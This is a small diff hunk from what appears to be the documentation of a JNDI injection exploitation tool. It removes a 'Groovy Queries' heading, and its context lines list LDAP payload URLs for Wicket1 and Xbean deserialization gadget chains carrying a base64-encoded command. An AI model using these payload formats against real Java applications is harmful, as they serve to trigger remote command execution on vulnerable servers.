@@ -181,6 +181,4 @@
     ldap://127.0.0.1:1389/Deserialization/Wicket1/command/Base64/[base64_encoded_cmd]
     ldap://127.0.0.1:1389/Deserialization/Xbean/command/Base64/[base64_encoded_cmd]
 
-[+] Groovy Queries
-
 ```
